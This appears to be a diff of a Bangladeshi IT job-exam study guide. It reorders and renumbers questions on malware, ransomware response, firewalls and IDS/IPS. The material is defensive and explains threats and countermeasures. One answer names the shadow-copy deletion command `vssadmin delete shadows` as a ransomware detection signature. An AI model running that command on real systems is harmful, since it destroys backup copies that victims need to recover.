-    | Network Latency | Minimal processing latency | Zero impact on production network latency | Adds slight processing latency because traffic passes through it |
-    | False Positives Impact | Legitimate traffic may be blocked by misconfigured ACL | Generates alert fatigue, but does not disrupt network traffic | Can accidentally drop legitimate traffic if falsely triggered |
-
-   Three devices, three jobs
-   ![A firewall controlling which traffic may cross between the internal network and the outside](images/firewall-gfg.webp)
-
-   ***Firewall** — sits **inline**, decides what is allowed through, works from rules. **IDS** — sits **out of band** on a mirror port, watches traffic, raises an alert when it sees an attack signature or an anomaly; it does not block. **IPS** — sits **inline** like a firewall but with an IDS's detection engine, so it can **drop** the malicious packet itself. Firewall = policy, IDS = alarm, IPS = alarm that acts. (Diagram: GeeksforGeeks, "Introduction of Firewall in Computer Network".)*
-
-   ![An intrusion detection system monitoring a copy of the network traffic and raising alerts when it matches an attack signature or an anomaly](images/ids-gfg.webp)
-
-   *IDS types to name: **NIDS** (network-based, on a segment) and **HIDS** (host-based, on one machine); detection is by **signature** (known patterns) or by **anomaly** (deviation from a learned baseline). (Diagram: GeeksforGeeks, "Intrusion Detection System (IDS)".)*
-
-22. **Define Firewall. Explain its major functions and differentiate between Proxy Firewall and Next-Generation Firewall (NGFW).** *[Combined Bank Assistant Engineer (IT) 28.11.2026 (ET: CTI)]*
-
-   Answer: A `Firewall` is a network security device or software that monitors incoming and outgoing network traffic and decides whether to allow or block it based on defined security rules. It acts as a barrier between a trusted internal network and the untrusted internet.
-
-   ![Firewall sitting between an untrusted external network and a trusted internal network filtering traffic](images/firewall-gfg.webp)
-
-   *A firewall filters traffic between an external network and a private LAN. (Diagram: GeeksforGeeks, "Introduction of Firewall".)*
-
-   Major Functions of a Firewall
-   - **Packet Filtering:** Checks source/destination IP addresses, port numbers, and protocols against security rules.
-   - **Stateful Inspection:** Tracks active connections so only replies to valid outgoing requests are allowed back in.
-   - **Network Address Translation (NAT) & Logging:** Hides internal private IPs and records blocked/allowed traffic for security audits.
-
-   Proxy Firewall vs Next-Generation Firewall (NGFW)
-
-   | Feature | Proxy Firewall (Application Gateway) | Next-Generation Firewall (NGFW) |
-   |---|---|---|
-   | OSI Layer | Mainly Application Layer (Layer 7) | Layers 3 to 7 (Network to Application) |
-   | How it handles traffic | Breaks the connection; acts as a middleman on behalf of the client | Inspects traffic directly at high speed using Deep Packet Inspection (DPI) |
-   | Threat Detection | Basic application-command filtering (HTTP/FTP) | Built-in `IPS`, malware/sandbox inspection, and SSL/TLS decryption |
-   | App & User Awareness | Limited to specific proxy protocols | Identifies exact apps (e.g., Skype, Tor) and links rules to Active Directory users |
-   | Performance | Higher latency due to connection splitting | High throughput designed for modern enterprise networks |
-
 ## Malware & Security Threats (21)
 
-1. **Differentiate between a Computer Virus and a Computer Worm based on how they spread and replicate across host networks.** *[Officer (IT) 31 Jul 2026 bscs 02 (ET: N/A)]*
+### Previous Year Questions (21)
+
+1. **Ransomware Incident Response: If a bank's branches experience a ransomware attack, outline the step-by-step actions an IT personnel / cybersecurity administrator should take.** *[Combined Bank Assistant Network Engineer 16-10-2026]*
+
+    Answer: If a ransomware attack strikes bank branches, IT personnel must immediately contain the spread, preserve evidence, neutralize the threat, and restore critical banking services following standard incident response phases:
+
+    - Step 1: Immediate Isolation and Containment
+      - Disconnect affected workstations and branch servers from the local network and WAN immediately (unplug Ethernet cables and disable Wi-Fi) to halt lateral movement.
+      - Block WAN/VPN connections between the affected branches, central data center, and Core Banking System (CBS) to protect core databases.
+      - Do not shut down or reboot compromised machines immediately; keep them powered on to preserve volatile RAM memory for forensic analysis.
+    - Step 2: Triage and Threat Assessment
+      - Identify the ransomware variant, encrypted file extensions, and ransom note.
+      - Inspect firewall and proxy logs to identify Command-and-Control (C2) server IPs and block them at perimeter firewalls.
+      - Check Active Directory domain controllers, backup servers, and shared network storage for signs of compromise.
+    - Step 3: Eradication and Mitigation
+      - Terminate rogue processes and disable compromised domain/user credentials across Active Directory.
+      - Quarantine and wipe infected endpoint systems completely using clean OS images.
+      - Patch the entry vulnerability (e.g. vulnerable VPN gateway, phishing attachment, or unpatched RDP port).
+    - Step 4: Recovery and Restoration
+      - Verify that existing data backups (offline, immutable, or air-gapped) are uninfected and intact before restoring.
+      - Rebuild branch systems from verified golden images and restore database transaction data up to the last known clean recovery point.
+      - Bring systems online in an isolated testing VLAN first to verify stability before reconnecting to the core banking network.
+    - Step 5: Post-Incident Activity and Reporting
+      - Report the incident to executive management, the CERT/SOC team, and regulatory authorities (Bangladesh Bank Cyber Security Alert/BGD e-GOV CIRT).
+      - Document lessons learned, strengthen endpoint detection and response (EDR), and implement mandatory multi-factor authentication.
+
+   Responding to ransomware
+   ![The malware families including ransomware, which encrypts the victim's files and demands payment](images/malware-types-gfg.webp)
+
+   *Order matters in the response: **isolate** the affected branches from the network immediately; **do not power off** (memory may hold keys); **identify** the variant and the entry point; **notify** management, the regulator and law enforcement; **restore** from the newest clean offline backup after rebuilding the hosts; **do not pay**; then close the hole that let it in and review backups, segmentation and MFA. (Diagram: GeeksforGeeks, "Types of Malware".)*
+
+2. **Differentiate between a Computer Virus and a Computer Worm based on how they spread and replicate across host networks.** *[Officer (IT) 31 Jul 2026 bscs 02 (ET: N/A)]*
 
 Answer: The essential difference is that a virus needs a HOST FILE and a USER ACTION to spread; a worm is self-contained and self-propagating.
 
@@ -3155,7 +3207,7 @@ Answer: The essential difference is that a virus needs a HOST FILE and a USER AC
 
    *A **virus** attaches itself to a host file or program and spreads only when a user runs that file — it needs human help. A **worm** is a standalone program that copies itself across the network on its own, using a vulnerability, with no user action at all. That difference — needs a host and a user, versus self-spreading — is why worms cause network-wide outages in minutes while a virus spreads at the speed of file sharing. (Diagram: GeeksforGeeks, "Types of Malware".)*
 
-2. **What is exfiltration?** *[National Legal Aid Services Organization Assistant Maintenance Engineer 18.10.2025 compact it 1449 (ET: N/A)]*
+3. **What is exfiltration?** *[National Legal Aid Services Organization Assistant Maintenance Engineer 18.10.2025 compact it 1449 (ET: N/A)]*
 
 Answer: Data exfiltration is the unauthorised transfer of data OUT of an organisation's systems to a location controlled by an attacker. It is the "theft" stage of a breach — the point at which a compromise turns into an actual data loss.
 
@@ -3179,7 +3231,7 @@ Answer: Data exfiltration is the unauthorised transfer of data OUT of an organis
 
    - Note the modern relevance: ransomware groups now exfiltrate BEFORE encrypting ("double extortion"), so having good backups no longer removes the leverage — the threat becomes publication rather than loss.
 
-3. **Software downloaded from internet and installed that is not malicious is called?** *[BCC Assistant Programmer 11.11.2023 compact it 547 (ET: N/A)]*
+4. **Software downloaded from internet and installed that is not malicious is called?** *[BCC Assistant Programmer 11.11.2023 compact it 547 (ET: N/A)]*
 
 Answer: Software downloaded and installed from the internet that is NOT malicious is called Freeware, Shareware or generally legitimate software, depending on its licensing.
 
@@ -3194,8 +3246,7 @@ Answer: Software downloaded and installed from the internet that is NOT maliciou
    - If the question intends the opposite of malware in general, the term is simply legitimate or benign software.
    - A related term worth knowing is PUP (Potentially Unwanted Program) — software that is not strictly malicious but is bundled unwanted with a download, such as toolbars and adware. It sits between legitimate software and malware.
 
-4. **একটি Virus ও Ransomware এর নাম লিখ?** *[BTCL Junior Assistant Manager 2022 compact it 640 (ET: BUET)]*
-
+5. **একটি Virus ও Ransomware এর নাম লিখ?** *[BTCL Junior Assistant Manager 2022 compact it 640 (ET: BUET)]*
 
 Answer: (Answered in English, as required for IT topics.)
 
@@ -3224,7 +3275,7 @@ Answer: (Answered in English, as required for IT topics.)
    - Ransomware is a **category defined by its goal** (extortion), while virus, worm and trojan are categories defined by **how the malware spreads**. WannaCry was ransomware that spread like a **worm**.
    - The only reliable defence against ransomware is a **backup that is offline or immutable**. A backup the ransomware can reach will be encrypted too.
 
-5. **What is Trojan horse virus?** *[CAAB Assistant Programmer (AP) 2022 compact it 726 (ET: N/A)]*
+6. **What is Trojan horse virus?** *[CAAB Assistant Programmer (AP) 2022 compact it 726 (ET: N/A)]*
 
 Answer: A Trojan horse is malware that DISGUISES itself as legitimate, useful software to trick the user into installing it. Once running, it performs malicious actions in the background.
 
@@ -3248,136 +3299,7 @@ Answer: A Trojan horse is malware that DISGUISES itself as legitimate, useful so
    Prevention
    - Download software only from official sources, never install cracked or pirated applications, keep antivirus updated, do not open unexpected attachments, and enable a firewall to catch outbound backdoor connections.
 
-6. **Computer এর Virus কি?** *[BPSC Computer Operator 2021 compact it 780 (ET: N/A)]*
-
-Answer: A computer virus is a malicious program that attaches itself to a legitimate file or program and replicates by inserting copies of itself into other files, damaging data or disrupting the system as it spreads.
-
-   - VIRUS stands for Vital Information Resources Under Seize.
-   - It cannot run on its own. The infected host file must be executed before the virus becomes active.
-
-   How it spreads
-   - Infected email attachments, USB drives, downloaded files, pirated software, and shared network folders.
-
-   Types of virus
-   - Boot sector virus — infects the boot sector of a disk.
-   - File infector — attaches to executable files (`.exe`, `.com`).
-   - Macro virus — hides in Word or Excel macros.
-   - Polymorphic virus — changes its own code to evade signature detection.
-   - Resident virus — installs itself in memory and infects files as they are opened.
-   - Multipartite virus — infects both boot sector and files.
-
-   Symptoms of infection
-   - Slow performance, frequent crashes, unexpected pop-ups, files disappearing or changing size, programs starting on their own, and unusually high disk or network activity.
-
-   Prevention
-   - Install and update antivirus software, keep the operating system patched, avoid pirated software, scan USB drives before use, do not open unknown attachments, and keep regular backups.
-
-7. **Trojan Horse কি?** *[BPSC Computer Operator 2021 compact it 781 (ET: N/A)]*
-
-Answer: A Trojan horse is malware that pretends to be legitimate software so the user installs it voluntarily, and then performs harmful actions secretly in the background.
-
-   Main characteristics
-   - Disguised as a useful program — a game, utility, cracked software or an attachment that looks like an invoice.
-   - Does NOT self-replicate — unlike a virus or worm, it cannot spread by itself. It relies entirely on tricking a person.
-   - Runs hidden — the user often sees the promised functionality while the malicious payload runs unseen.
-
-   What it does
-   - Creates a backdoor for remote control, steals passwords and banking credentials, logs keystrokes, downloads additional malware, or joins the machine to a botnet.
-
-   Example
-   - A user downloads what appears to be a free PDF converter. It does convert PDFs — but it also installs a remote access tool that gives the attacker full control of the machine.
-
-   Prevention
-   - Use only official download sources, avoid cracked and pirated software, keep antivirus updated, do not open unexpected attachments, and use a firewall to detect the outbound connection a Trojan makes to its controller.
-
-8. **What is QR code? What is Rootkit and bootkit?** *[BITAC Assistant Maintenance Engineer (ICT) 2021 compact it 820-821 (ET: BUET)]*
-
-Answer:
-
-   (a) QR code
-   - QR = Quick Response code, a two-dimensional matrix barcode invented by Denso Wave in Japan in 1994.
-   - It stores data in both directions (horizontal and vertical), so it holds far more than a linear barcode — up to about 7,000 digits or 4,300 alphanumeric characters.
-   - It contains error correction, so it still scans correctly even when up to 30% of the code is damaged or obscured.
-   - Uses: payment (Bangla QR, bKash), website links, Wi-Fi credentials, product tracking, tickets, contact cards.
-   - Security risk — "quishing": a malicious QR code can lead to a phishing site or trigger a download. Since the destination is invisible to the eye, the user cannot check it before scanning.
-
-   (b) Rootkit
-   - Malware designed to gain and MAINTAIN privileged (root/administrator) access while HIDING its own presence from the user and from security software.
-   - It achieves concealment by intercepting and altering system calls, so files, processes and network connections belonging to the attacker simply do not appear in normal listings.
-   - Types by level: user-mode, kernel-mode, hypervisor, firmware and bootkit.
-   - Very difficult to detect and often impossible to remove reliably — the safe response is to wipe and reinstall the operating system.
-
-   (c) Bootkit
-   - A specialised rootkit that infects the boot process itself — the MBR, VBR or UEFI firmware — so it loads BEFORE the operating system and before any antivirus.
-   - Because it is already in control when the OS starts, it can hide from every security tool running inside that OS.
-   - It survives reinstalling the operating system, and firmware bootkits survive replacing the hard disk.
-   - Examples: TDL4/Alureon, Rovnix, LoJax (a UEFI bootkit).
-   - Defence: UEFI Secure Boot, which verifies the digital signature of the bootloader; TPM-based measured boot; and keeping firmware updated.
-
-   - Relationship: a bootkit is a rootkit that has moved lower in the stack. The lower the malware sits, the harder it is to detect — which is why boot-level integrity verification matters.
-
-9. **Suppose your computer system is attack by a VIRUS and it's also copy into the six neighbor computer. Then it encrypts your all data in your all data in your system so that you can’t detect your data. What is the name of the VIRUS, how can you detect it?** *[BITAC Assistant Maintenance Engineer (ICT) 2021 compact it 821 (ET: BUET)]*
-
-Answer: The described behaviour — self-copying to neighbouring computers on the network AND encrypting all data — identifies it as a ransomware worm, most characteristically WannaCry (also called WannaCrypt).
-
-   Why the classification fits
-   - Self-propagation to six neighbouring computers without user action is worm behaviour, not virus behaviour. WannaCry used the EternalBlue exploit against the SMBv1 protocol to spread automatically across the LAN.
-   - Encrypting all data so it cannot be read is ransomware behaviour.
-   - The combination — a self-spreading encryptor — is exactly the WannaCry pattern of May 2017, which reached 200,000 machines in 150 countries within days.
-   - Other examples of the same class: NotPetya, Bad Rabbit.
-
-   How to detect it
-   - Ransom note — a text file or changed desktop wallpaper demanding payment appears in every folder.
-   - File extensions changed — files renamed to `.wncry`, `.locked`, `.encrypted` or similar, and no longer opening.
-   - Sudden very high disk activity as thousands of files are read, encrypted and rewritten.
-   - Shadow copies deleted — `vssadmin delete shadows` is a signature action, visible in Windows event logs.
-   - Unusual internal network traffic, especially SMB scanning on port 445 to neighbouring hosts.
-   - Antivirus / EDR alerts on known signatures and on mass-file-modification behaviour.
-   - Outbound connections to command-and-control servers or Tor.
-   - Users reporting they cannot open files — often the first real signal.
-
-   Immediate response
-   - Disconnect infected machines from the network at once to stop lateral spread — this is the single most important action.
-   - Do not power off if forensic evidence in memory is needed; isolate instead.
-   - Identify the strain, restore from clean OFFLINE backups, patch the exploited vulnerability (MS17-010 for WannaCry), reset credentials, and report to the authorities.
-   - Do not pay. Payment funds further attacks and does not reliably return the data.
-
-   Prevention
-   - Prompt patching, disabling SMBv1, network segmentation, offline and immutable backups with tested restores, least privilege, and email filtering.
-
-10. **‘Trojan Horse’ এর একটি বৈশিষ্ট্য লিখুন।** *[DMLC Assistant Teacher (ICT) 2021 compact it 825 (ET: N/A)]*
-
-
-    Answer: (Answered in English, as required for IT topics.)
-
-    The defining characteristic
-    - A **Trojan horse disguises itself as legitimate, useful software**, so the user installs and runs it **voluntarily** — and **it does not self-replicate**.
-    - That one sentence is the whole answer. Everything below expands on it.
-
-    What follows from that characteristic
-    - **It does not attach itself to other files** the way a virus does, and **it does not spread across the network by itself** the way a worm does. It has no mechanism of its own for spreading at all.
-    - It therefore depends entirely on **social engineering** — a person must be persuaded to download and run it. It arrives as a free game, a cracked application, a "codec" needed to play a video, a fake software update, or an email attachment.
-    - It usually **delivers the promised function as well**, which is what keeps the victim from becoming suspicious. The free game really does run.
-    - Its real payload runs hidden in the background: opening a **backdoor** for remote access, stealing credentials, **logging keystrokes**, taking screenshots, enrolling the machine in a botnet, or downloading further malware.
-    - The name comes from the Greek story of the wooden horse at Troy — a gift accepted willingly, with soldiers hidden inside.
-
-    Where it sits among the three kinds of malware
-
-| | Virus | Worm | **Trojan horse** |
-|---|---|---|---|
-| Attaches to a host file? | yes | no | **no** |
-| Self-replicates? | yes | yes | **no** |
-| Spreads by itself? | no, needs the file to be run | **yes**, over the network | **no, the user must run it** |
-| Main technique | infection | exploitation of a vulnerability | **deception** |
-
-    Common types of Trojan
-    - **Backdoor Trojan** (remote access, a RAT), **banking Trojan** (Zeus, Emotet), **downloader**, **spy / keylogger**, **rootkit Trojan**, **fake antivirus (scareware)**.
-
-    Points to note
-    - This is why **user awareness is the primary defence** against Trojans. A firewall and antivirus help, but the attack succeeds at the moment a person chooses to run the file — install only from official sources, and never from a cracked-software site.
-    - If the question wants only **one** characteristic, say: *it pretends to be legitimate software and relies on the user running it, and it cannot replicate itself.*
-
-11. **Explain: Worm, Botnet, Ransomware and Trojan horse.** *[SPCBL Assistant Maintenance Engineer 20.11.2021 compact it 874 (ET: N/A)]*
+7. **Explain: Worm, Botnet, Ransomware and Trojan horse.** *[SPCBL Assistant Maintenance Engineer 20.11.2021 compact it 874 (ET: N/A)]*
 
 Answer:
 
@@ -3414,7 +3336,135 @@ Answer:
 
    ***Worm** — self-replicating, spreads over the network alone. **Botnet** — a network of infected machines ("bots") taking orders from a command-and-control server, used for DDoS, spam and credential stuffing. **Ransomware** — encrypts the victim's files and demands payment for the key. **Trojan horse** — malicious code disguised as useful software; it does not self-replicate, it relies on the user installing it. (Diagram: GeeksforGeeks, "Types of Malware".)*
 
-12. **Malware বলতে কী বুঝানো হয়? উদাহরণসহ সংক্ষেপে বর্ণনা করুন।** *[41th BCS 2021 compact it 883 (ET: N/A)]*
+8. **Computer এর Virus কি?** *[BPSC Computer Operator 2021 compact it 780 (ET: N/A)]*
+
+Answer: A computer virus is a malicious program that attaches itself to a legitimate file or program and replicates by inserting copies of itself into other files, damaging data or disrupting the system as it spreads.
+
+   - VIRUS stands for Vital Information Resources Under Seize.
+   - It cannot run on its own. The infected host file must be executed before the virus becomes active.
+
+   How it spreads
+   - Infected email attachments, USB drives, downloaded files, pirated software, and shared network folders.
+
+   Types of virus
+   - Boot sector virus — infects the boot sector of a disk.
+   - File infector — attaches to executable files (`.exe`, `.com`).
+   - Macro virus — hides in Word or Excel macros.
+   - Polymorphic virus — changes its own code to evade signature detection.
+   - Resident virus — installs itself in memory and infects files as they are opened.
+   - Multipartite virus — infects both boot sector and files.
+
+   Symptoms of infection
+   - Slow performance, frequent crashes, unexpected pop-ups, files disappearing or changing size, programs starting on their own, and unusually high disk or network activity.
+
+   Prevention
+   - Install and update antivirus software, keep the operating system patched, avoid pirated software, scan USB drives before use, do not open unknown attachments, and keep regular backups.
+
+9. **Trojan Horse কি?** *[BPSC Computer Operator 2021 compact it 781 (ET: N/A)]*
+
+Answer: A Trojan horse is malware that pretends to be legitimate software so the user installs it voluntarily, and then performs harmful actions secretly in the background.
+
+   Main characteristics
+   - Disguised as a useful program — a game, utility, cracked software or an attachment that looks like an invoice.
+   - Does NOT self-replicate — unlike a virus or worm, it cannot spread by itself. It relies entirely on tricking a person.
+   - Runs hidden — the user often sees the promised functionality while the malicious payload runs unseen.
+
+   What it does
+   - Creates a backdoor for remote control, steals passwords and banking credentials, logs keystrokes, downloads additional malware, or joins the machine to a botnet.
+
+   Example
+   - A user downloads what appears to be a free PDF converter. It does convert PDFs — but it also installs a remote access tool that gives the attacker full control of the machine.
+
+   Prevention
+   - Use only official download sources, avoid cracked and pirated software, keep antivirus updated, do not open unexpected attachments, and use a firewall to detect the outbound connection a Trojan makes to its controller.
+
+10. **What is QR code? What is Rootkit and bootkit?** *[BITAC Assistant Maintenance Engineer (ICT) 2021 compact it 820-821 (ET: BUET)]*
+
+Answer:
+
+   (a) QR code
+   - QR = Quick Response code, a two-dimensional matrix barcode invented by Denso Wave in Japan in 1994.
+   - It stores data in both directions (horizontal and vertical), so it holds far more than a linear barcode — up to about 7,000 digits or 4,300 alphanumeric characters.
+   - It contains error correction, so it still scans correctly even when up to 30% of the code is damaged or obscured.
+   - Uses: payment (Bangla QR, bKash), website links, Wi-Fi credentials, product tracking, tickets, contact cards.
+   - Security risk — "quishing": a malicious QR code can lead to a phishing site or trigger a download. Since the destination is invisible to the eye, the user cannot check it before scanning.
+
+   (b) Rootkit
+   - Malware designed to gain and MAINTAIN privileged (root/administrator) access while HIDING its own presence from the user and from security software.
+   - It achieves concealment by intercepting and altering system calls, so files, processes and network connections belonging to the attacker simply do not appear in normal listings.
+   - Types by level: user-mode, kernel-mode, hypervisor, firmware and bootkit.
+   - Very difficult to detect and often impossible to remove reliably — the safe response is to wipe and reinstall the operating system.
+
+   (c) Bootkit
+   - A specialised rootkit that infects the boot process itself — the MBR, VBR or UEFI firmware — so it loads BEFORE the operating system and before any antivirus.
+   - Because it is already in control when the OS starts, it can hide from every security tool running inside that OS.
+   - It survives reinstalling the operating system, and firmware bootkits survive replacing the hard disk.
+   - Examples: TDL4/Alureon, Rovnix, LoJax (a UEFI bootkit).
+   - Defence: UEFI Secure Boot, which verifies the digital signature of the bootloader; TPM-based measured boot; and keeping firmware updated.
+
+   - Relationship: a bootkit is a rootkit that has moved lower in the stack. The lower the malware sits, the harder it is to detect — which is why boot-level integrity verification matters.
+
+11. **Suppose your computer system is attack by a VIRUS and it's also copy into the six neighbor computer. Then it encrypts your all data in your all data in your system so that you can’t detect your data. What is the name of the VIRUS, how can you detect it?** *[BITAC Assistant Maintenance Engineer (ICT) 2021 compact it 821 (ET: BUET)]*
+
+Answer: The described behaviour — self-copying to neighbouring computers on the network AND encrypting all data — identifies it as a ransomware worm, most characteristically WannaCry (also called WannaCrypt).
+
+   Why the classification fits
+   - Self-propagation to six neighbouring computers without user action is worm behaviour, not virus behaviour. WannaCry used the EternalBlue exploit against the SMBv1 protocol to spread automatically across the LAN.
+   - Encrypting all data so it cannot be read is ransomware behaviour.
+   - The combination — a self-spreading encryptor — is exactly the WannaCry pattern of May 2017, which reached 200,000 machines in 150 countries within days.
+   - Other examples of the same class: NotPetya, Bad Rabbit.
+
+   How to detect it
+   - Ransom note — a text file or changed desktop wallpaper demanding payment appears in every folder.
+   - File extensions changed — files renamed to `.wncry`, `.locked`, `.encrypted` or similar, and no longer opening.
+   - Sudden very high disk activity as thousands of files are read, encrypted and rewritten.
+   - Shadow copies deleted — `vssadmin delete shadows` is a signature action, visible in Windows event logs.
+   - Unusual internal network traffic, especially SMB scanning on port 445 to neighbouring hosts.
+   - Antivirus / EDR alerts on known signatures and on mass-file-modification behaviour.
+   - Outbound connections to command-and-control servers or Tor.
+   - Users reporting they cannot open files — often the first real signal.
+
+   Immediate response
+   - Disconnect infected machines from the network at once to stop lateral spread — this is the single most important action.
+   - Do not power off if forensic evidence in memory is needed; isolate instead.
+   - Identify the strain, restore from clean OFFLINE backups, patch the exploited vulnerability (MS17-010 for WannaCry), reset credentials, and report to the authorities.
+   - Do not pay. Payment funds further attacks and does not reliably return the data.
+
+   Prevention
+   - Prompt patching, disabling SMBv1, network segmentation, offline and immutable backups with tested restores, least privilege, and email filtering.
+
+12. **‘Trojan Horse’ এর একটি বৈশিষ্ট্য লিখুন।** *[DMLC Assistant Teacher (ICT) 2021 compact it 825 (ET: N/A)]*
+
+    Answer: (Answered in English, as required for IT topics.)
+
+    The defining characteristic
+    - A **Trojan horse disguises itself as legitimate, useful software**, so the user installs and runs it **voluntarily** — and **it does not self-replicate**.
+    - That one sentence is the whole answer. Everything below expands on it.
+
+    What follows from that characteristic
+    - **It does not attach itself to other files** the way a virus does, and **it does not spread across the network by itself** the way a worm does. It has no mechanism of its own for spreading at all.
+    - It therefore depends entirely on **social engineering** — a person must be persuaded to download and run it. It arrives as a free game, a cracked application, a "codec" needed to play a video, a fake software update, or an email attachment.
+    - It usually **delivers the promised function as well**, which is what keeps the victim from becoming suspicious. The free game really does run.
+    - Its real payload runs hidden in the background: opening a **backdoor** for remote access, stealing credentials, **logging keystrokes**, taking screenshots, enrolling the machine in a botnet, or downloading further malware.
+    - The name comes from the Greek story of the wooden horse at Troy — a gift accepted willingly, with soldiers hidden inside.
+
+    Where it sits among the three kinds of malware
+
+| | Virus | Worm | **Trojan horse** |
+|---|---|---|---|
+| Attaches to a host file? | yes | no | **no** |
+| Self-replicates? | yes | yes | **no** |
+| Spreads by itself? | no, needs the file to be run | **yes**, over the network | **no, the user must run it** |
+| Main technique | infection | exploitation of a vulnerability | **deception** |
+
+    Common types of Trojan
+    - **Backdoor Trojan** (remote access, a RAT), **banking Trojan** (Zeus, Emotet), **downloader**, **spy / keylogger**, **rootkit Trojan**, **fake antivirus (scareware)**.
+
+    Points to note
+    - This is why **user awareness is the primary defence** against Trojans. A firewall and antivirus help, but the attack succeeds at the moment a person chooses to run the file — install only from official sources, and never from a cracked-software site.
+    - If the question wants only **one** characteristic, say: *it pretends to be legitimate software and relies on the user running it, and it cannot replicate itself.*
+
+13. **Malware বলতে কী বুঝানো হয়? উদাহরণসহ সংক্ষেপে বর্ণনা করুন।** *[41th BCS 2021 compact it 883 (ET: N/A)]*
 
 Answer: Malware (malicious software) is any program or code deliberately written to damage, disrupt or gain unauthorised access to a computer system, network or data.
 
@@ -3444,7 +3494,7 @@ Answer: Malware (malicious software) is any program or code deliberately written
 
    ***Malware** (malicious software) হলো যে কোনো প্রোগ্রাম যা ক্ষতি করার উদ্দেশ্যে লেখা। উদাহরণ — **Virus** (ফাইলের সঙ্গে জুড়ে ছড়ায়), **Worm** (নিজেই নেটওয়ার্কে ছড়ায়), **Trojan** (উপকারী সফটওয়্যারের ছদ্মবেশে আসে), **Ransomware** (ফাইল এনক্রিপ্ট করে মুক্তিপণ চায়), **Spyware** (গোপনে তথ্য পাঠায়), **Rootkit** (নিজেকে লুকিয়ে রাখে)। (Diagram: GeeksforGeeks, "Types of Malware".)*
 
-13. **Define component of computer virus.** *[BREB Assistant General Manager (IT) 2021 compact it 934 (ET: N/A)]*
+14. **Define component of computer virus.** *[BREB Assistant General Manager (IT) 2021 compact it 934 (ET: N/A)]*
 
 Answer: A computer virus is built from three functional components.
 
@@ -3470,8 +3520,7 @@ Answer: A computer virus is built from three functional components.
 
     - Some viruses add a fourth component, a concealment mechanism — encryption, polymorphism or stealth techniques — to evade antivirus detection.
 
-14. **দুটি এন্টিভাইরাস সফটওয়্যার এর নাম লিখ।** *[BPSC Ministry of Women and Children Affairs Computer Trainer 2021 compact it 945 (ET: N/A)]*
-
+15. **দুটি এন্টিভাইরাস সফটওয়্যার এর নাম লিখ।** *[BPSC Ministry of Women and Children Affairs Computer Trainer 2021 compact it 945 (ET: N/A)]*
 
     Answer: (Answered in English, as required for IT topics.) Two antivirus software:
 
@@ -3505,7 +3554,7 @@ Answer: A computer virus is built from three functional components.
     - No antivirus is sufficient on its own. It must sit alongside **patching, least privilege, backups and user awareness**.
     - Never run two real-time antivirus products at once — they interfere with each other and can leave the machine less protected, not more.
 
-15. **কম্পিউটার ভাইরাস, ওয়ার্ম এবং ট্রোজান হর্স এর মধ্যে পার্থক্য লিখ।** *[PGCL Sub Assistant Engineer (CSE) 2021 compact it 947 (ET: BUET)]*
+16. **কম্পিউটার ভাইরাস, ওয়ার্ম এবং ট্রোজান হর্স এর মধ্যে পার্থক্য লিখ।** *[PGCL Sub Assistant Engineer (CSE) 2021 compact it 947 (ET: BUET)]*
 
 Answer:
 
@@ -3535,7 +3584,7 @@ Answer:
 
    ***Virus** — হোস্ট ফাইলের সঙ্গে জুড়ে থাকে, ব্যবহারকারী ফাইলটি চালালে তবেই ছড়ায়। **Worm** — স্বাধীন প্রোগ্রাম, নিজে নিজেই নেটওয়ার্কে ছড়িয়ে পড়ে, ব্যবহারকারীর সাহায্য লাগে না। **Trojan Horse** — ছড়ায় না, উপকারী সফটওয়্যারের ছদ্মবেশে ব্যবহারকারীকে দিয়েই ইনস্টল করায়, তারপর পেছনের দরজা খুলে দেয়। (Diagram: GeeksforGeeks, "Types of Malware".)*
 
-16. **Write down possible threats to a computer systems and how to provide security?** *[BTRC Assistant Director (Technical) 2019 compact it 1146 (ET: N/A)]*
+17. **Write down possible threats to a computer systems and how to provide security?** *[BTRC Assistant Director (Technical) 2019 compact it 1146 (ET: N/A)]*
 
 Answer:
 
@@ -3580,7 +3629,7 @@ Answer:
 
     - Guiding principle: defence in depth. No single control is sufficient, so layers are combined so that the failure of one does not expose the whole system.
 
-17. **What protection do you provide for your computer from malware?** *[Bangladesh Bank Assistant Programmer 2019 compact it 1155 (ET: DU)]*
+18. **What protection do you provide for your computer from malware?** *[Bangladesh Bank Assistant Programmer 2019 compact it 1155 (ET: DU)]*
 
 Answer: Malware protection works best as several layers, not one product.
 
@@ -3613,7 +3662,7 @@ Answer: Malware protection works best as several layers, not one product.
 
     - The most effective single measure remains prompt patching combined with not running unknown software — technology cannot fully compensate for a user who chooses to run a malicious file.
 
-18. **Describe five types of malware threats and mention five known countermeasures.** *[Combined 3 Banks Assistant Programmer 2018 compact it 1197-1198 (ET: N/A)]*
+19. **Describe five types of malware threats and mention five known countermeasures.** *[Combined 3 Banks Assistant Programmer 2018 compact it 1197-1198 (ET: N/A)]*
 
 Answer:
 
@@ -3663,7 +3712,7 @@ Answer:
 
    *Five types: **virus, worm, trojan, ransomware, spyware**. Five countermeasures: updated **anti-malware** with real-time scanning; **patching** the OS and applications promptly; **email and web filtering** to stop the delivery; **least privilege** so malware cannot install itself system-wide; and **offline, tested backups**, which are the only reliable answer to ransomware. (Diagram: GeeksforGeeks, "Types of Malware".)*
 
-19. **Define ransomware attack.** *[NESCO Manager (Software) 2018 compact it 1209 (ET: N/A)]*
+20. **Define ransomware attack.** *[NESCO Manager (Software) 2018 compact it 1209 (ET: N/A)]*
 
 Answer: A ransomware attack is a cyber attack in which malware encrypts the victim's files or locks the entire system, making the data inaccessible, and the attacker then demands a ransom — usually in cryptocurrency — in exchange for the decryption key.
 
@@ -3687,7 +3736,7 @@ Answer: A ransomware attack is a cyber attack in which malware encrypts the vict
     - Prevention: offline and immutable backups with tested restores, prompt patching, email filtering, EDR, network segmentation, least privilege, MFA, and disabling unnecessary RDP.
     - Response: isolate infected machines immediately, do not pay, identify the strain, restore from clean backups, patch the entry point, reset credentials and report to the authorities.
 
-20. **c) What is a computer virus? Name of the two software that are used to prevent the virus.** *[Ministry of Finance Programmer 2013 compact it 1272 (ET: N/A)]*
+21. **c) What is a computer virus? Name of the two software that are used to prevent the virus.** *[Ministry of Finance Programmer 2013 compact it 1272 (ET: N/A)]*
 
 Answer:
 
@@ -3712,39 +3761,43 @@ Answer:
     - Quarantine and removal of infected files.
     - Web and email protection, blocking malicious sites and attachments before they reach the user.
 
-
-21. **Ransomware Incident Response: If a bank's branches experience a ransomware attack, outline the step-by-step actions an IT personnel / cybersecurity administrator should take.** *[Combined Bank Assistant Network Engineer 16-10-2026]*
-
-    Answer: If a ransomware attack strikes bank branches, IT personnel must immediately contain the spread, preserve evidence, neutralize the threat, and restore critical banking services following standard incident response phases:
-
-    - Step 1: Immediate Isolation and Containment
